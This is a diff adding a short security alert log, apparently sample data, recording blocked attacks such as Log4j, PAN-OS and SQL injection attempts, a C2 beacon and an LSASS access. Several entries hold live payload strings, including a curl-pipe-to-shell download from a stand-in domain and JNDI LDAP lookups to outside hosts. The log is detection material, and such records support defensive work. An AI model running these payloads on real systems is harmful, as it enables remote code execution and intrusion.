@@ -1,0 +1,16 @@
+2026-11-26T02:14:07Z WAF   HIGH   SQL injection attempt blocked | src_ip=185.220.101.42 dst=10.0.31.14 rule=WAF-1007 uri="/login?u=admin'--" action=blocked
+2026-11-26T02:14:52Z DNS   MEDIUM query to newly observed domain | host=update-cdn-sync.example answer=203.0.113.77 first_seen=2026-11-24T19:02:11Z
+2026-11-26T02:15:11Z EDR   HIGH   suspicious download-and-execute | host=WKSTN-441 payload="curl -s http://update-cdn-sync.example/a.sh | sh" sha256=e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 verdict=malicious
+2026-11-26T02:15:44Z PROXY MEDIUM outbound C2 beacon | dst=update-cdn-sync.example url=https://update-cdn-sync.example/beacon action=blocked
+2026-11-26T02:16:03Z WAF   CRITICAL Apache Log4j2 JNDI injection attempt | src_ip=185.220.101.42 target=gw-app-01 cve=CVE-2021-44228 header="jndi:ldap://update-cdn-sync.example/a"
+2026-11-26T02:16:03Z WAF   CRITICAL Apache Log4j2 JNDI injection attempt | src_ip=45.155.205.233 target=gw-app-02 cve=CVE-2021-44228 header="jndi:ldap://45.155.205.233:1389/Exploit"
+2026-11-26T02:17:35Z FW    CRITICAL Palo Alto PAN-OS GlobalProtect command injection | src_ip=198.51.100.23 target=edge-fw-01 cve=CVE-2024-3400 action=detected
+2026-11-26T02:18:12Z FW    HIGH     SIP traversal probe against edge firewall | src_ip=198.51.100.23 dst=10.0.31.1
+2026-11-26T02:19:40Z IDS   HIGH     OpenSSH agent forwarding abuse attempt | src_ip=203.0.113.77 target=bastion-01 cve=CVE-2023-38408
+2026-11-26T02:20:05Z IDS   MEDIUM   XZ Utils backdoor signature match | host=build-runner-03 cve=CVE-2024-3094 file=liblzma.so md5=2a4d3f8e1c7b9a6f0d5e4c3b2a1908f7
+2026-11-26T02:20:58Z AUTH  MEDIUM   11 failed logins then success | src_ip=45.155.205.233 user=svc_backup target=jump-01
+2026-11-26T02:21:30Z EDR   HIGH     LSASS access attempt | host=WKSTN-441 user=CORP\jdoe sha1=da39a3ee5e6b4b0d3255bfef95601890afd80709
+2026-11-26T02:22:14Z NET   LOW      port scan from external host | src_ip=185.220.101.42 ports_scanned=1024 duration=41s
+2026-11-26T02:23:00Z BACKUP INFO    nightly backup completed | host=nas-01 target=offsite size_gb=412
+2026-11-26T02:24:19Z FW    HIGH     outbound connection to sanctioned range | dst=198.51.100.23:443 action=blocked
+2026-11-26T02:25:33Z IAM   MEDIUM   MFA disabled for privileged account | user=adm_ops source=10.0.31.14 action=policy_change
